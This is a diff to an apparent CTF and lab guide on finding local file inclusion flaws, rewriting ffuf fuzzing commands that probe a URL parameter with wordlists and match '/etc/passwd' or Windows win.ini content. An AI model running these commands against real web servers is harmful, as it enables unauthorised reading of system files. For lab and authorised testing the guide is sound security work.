@@ -12,9 +12,17 @@ For labs, CTFs and authorised penetration tests only.
 ## Step 1: find a way in
 
 ```bash
-ffuf -u 'http://<host>/<page>?<param>/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4'
-ffuf -u 'http://<host>/<page>?<param>/FUZZ' -w lfi-windows.txt -c -mr '\[fonts\]'
-Example: ffuf -u 'http://mafialive.thm/test.php?view=/var/www/html/development_testing/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4' 
+# Linux
+ffuf -u 'http://<host>/<page>?<param>=/<path>/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4'
+
+# Windows
+ffuf -u 'http://<host>/<page>?<param>=/<path>/FUZZ' -w lfi-windows.txt -c -mr '\[fonts\]'
+
+# Link shows no path? Leave it out
+ffuf -u 'http://<host>/<page>?<param>=FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4'
+
+# Example
+ffuf -u 'http://mafialive.thm/test.php?view=/var/www/html/development_testing/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4' 
 ```
 
 No hits? Put the folder from the site's normal link in front of `FUZZ`:
